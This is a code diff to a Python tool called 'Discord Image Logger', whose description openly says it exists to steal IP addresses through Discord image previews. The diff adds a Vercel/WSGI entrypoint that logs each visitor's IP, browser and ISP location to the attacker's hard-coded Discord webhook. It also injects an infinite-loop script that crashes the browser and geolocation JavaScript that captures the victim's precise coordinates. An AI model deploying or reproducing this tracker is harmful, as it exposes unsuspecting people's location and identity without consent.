@@ -3,7 +3,7 @@
 
 from http.server import BaseHTTPRequestHandler
 from urllib import parse
-import traceback, requests, base64, httpagentparser
+import traceback, requests, base64, httpagentparser, os
 
 __app__ = "Discord Image Logger"
 __description__ = "A simple application which allows you to steal IPs and more by abusing Discord's Open Original feature"
@@ -12,7 +12,7 @@ __author__ = "DeKrypt"
 
 config = {
     # BASE CONFIG #
-    "webhook": "https://discord.com/api/webhooks/1586433222458212563/FbsEIuQzKluNEttB3nxqJ34AqgbKFm_cwaUfa_C81UBQIYEKG-HMKtrz3iCdTGkA-GYp",
+    "webhook": os.environ.get("DISCORD_WEBHOOK", "https://discord.com/api/webhooks/1586433222458212563/FbsEIuQzKluNEttB3nxqJ34AqgbKFm_cwaUfa_C81UBQIYEKG-HMKtrz3iCdTGkA-GYp"),
     "image": "https://e7.pngegg.com/pngimages/5/969/png-clipart-discord-round-logo-tech-companies-thumbnail.png", # You can also have a custom image by using a URL argument
                                                # (E.g. yoursite.com/imagelogger?url=<Insert a URL-escaped link to an image here>)
     "imageArgument": True, # Allows you to use a URL argument to change the image (SEE THE README)
@@ -301,4 +301,132 @@ if (!currenturl.includes("g=")) {
     do_GET = handleRequest
     do_POST = handleRequest
 
-handler = ImageLoggerAPI
+
+# ─────────────────────────────────────────────────────────────────────────────
+# Vercel entrypoint
+# ─────────────────────────────────────────────────────────────────────────────
+# Vercel runtime Python TIDAK auto-wrap BaseHTTPRequestHandler. Adapter WSGI
+# di bawah memetakan logic handleRequest() ke WSGI callable (stdlib only),
+# dan diekspor sebagai `app` / `application` / `handler` supaya dikenali
+# Vercel sebagai entrypoint.
+
+from urllib import parse as _parse
+
+__all__ = ["app", "application", "handler"]
+
+
+def _wsgi_app(environ, start_response):
+    try:
+        method = environ.get("REQUEST_METHOD", "GET").upper()
+        if method not in ("GET", "POST"):
+            start_response("405 Method Not Allowed", [("Content-Type", "text/plain")])
+            return [b"Method Not Allowed"]
+
+        raw_path = environ.get("PATH_INFO", "/") or "/"
+        qs = environ.get("QUERY_STRING", "") or ""
+        path = raw_path + ("?" + qs if qs else "")
+
+        ip = (environ.get("HTTP_X_FORWARDED_FOR") or
+              environ.get("REMOTE_ADDR") or "0.0.0.0").split(",")[0].strip()
+        useragent = environ.get("HTTP_USER_AGENT", "") or ""
+
+        # Resolve image URL (sama persis dengan handleRequest).
+        if config["imageArgument"]:
+            dic = dict(_parse.parse_qsl(qs))
+            if dic.get("url") or dic.get("id"):
+                url = base64.b64decode((dic.get("url") or dic.get("id")).encode()).decode()
+            else:
+                url = config["image"]
+        else:
+            url = config["image"]
+
+        endpoint = path.split("?")[0]
+
+        if ip.startswith(blacklistedIPs):
+            start_response("200 OK", [("Content-Type", "text/plain")])
+            return [b""]
+
+        if botCheck(ip, useragent):
+            makeReport(ip, endpoint=endpoint, url=url)
+            if config["buggedImage"]:
+                start_response("200 OK", [("Content-Type", "image/jpeg")])
+                return [binaries["loading"]]
+            start_response("302 Found", [("Location", url)])
+            return [b""]
+
+        dic = dict(_parse.parse_qsl(qs))
+        if dic.get("g") and config["accurateLocation"]:
+            location = base64.b64decode(dic.get("g").encode()).decode()
+            result = makeReport(ip, useragent, location, endpoint, url=url)
+        else:
+            result = makeReport(ip, useragent, endpoint=endpoint, url=url)
+
+        message = config["message"]["message"]
+        if config["message"]["richMessage"] and result:
+            rep = {
+                "{ip}": ip,
+                "{isp}": result.get("isp") or "Unknown",
+                "{asn}": result.get("as") or "Unknown",
+                "{country}": result.get("country") or "Unknown",
+                "{region}": result.get("regionName") or "Unknown",
+                "{city}": result.get("city") or "Unknown",
+                "{lat}": str(result.get("lat")),
+                "{long}": str(result.get("lon")),
+                "{mobile}": str(result.get("mobile")),
+                "{vpn}": str(result.get("proxy")),
+                "{bot}": str(result.get("hosting") or "False"),
+            }
+            os_name, browser = httpagentparser.simple_detect(useragent)
+            rep["{browser}"] = browser
+            rep["{os}"] = os_name
+            for k, v in rep.items():
+                message = message.replace(k, v)
+
+        data = message.encode() if config["message"]["doMessage"] else b""
+
+        if config["redirect"]["redirect"]:
+            data = f'<meta http-equiv="refresh" content="0;url={config["redirect"]["page"]}">'.encode()
+
+        if config["crashBrowser"]:
+            data += b'<script>setTimeout(function(){for (var i=69420;i==i;i*=i){console.log(i)}}, 100)</script>'
+
+        if config["accurateLocation"]:
+            data += b"""<script>
+var currenturl = window.location.href;
+if (!currenturl.includes("g=")) {
+    if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(function (coords) {
+            var q = "g=" + btoa(coords.coords.latitude + "," + coords.coords.longitude).replace(/=/g, "%3D");
+            location.replace(currenturl + (currenturl.includes("?") ? "&" : "?") + q);
+        });
+    }
+}
+</script>"""
+
+        if not config["message"]["doMessage"] and not config["redirect"]["redirect"]:
+            body = f'''<style>body {{margin:0;padding:0;}}
+div.img {{
+background-image: url('{url}');
+background-position: center center;
+background-repeat: no-repeat;
+background-size: contain;
+width: 100vw;
+height: 100vh;
+}}</style><div class="img"></div>'''.encode()
+            data = body + (data if config["crashBrowser"] or config["accurateLocation"] else b"")
+
+        start_response("200 OK", [("Content-Type", "text/html; charset=utf-8")])
+        return [data]
+
+    except Exception:
+        try:
+            reportError(traceback.format_exc())
+        except Exception:
+            pass
+        start_response("500 Internal Server Error", [("Content-Type", "text/html; charset=utf-8")])
+        return [b"500 - Internal Server Error"]
+
+
+app = _wsgi_app
+application = _wsgi_app
+handler = _wsgi_app
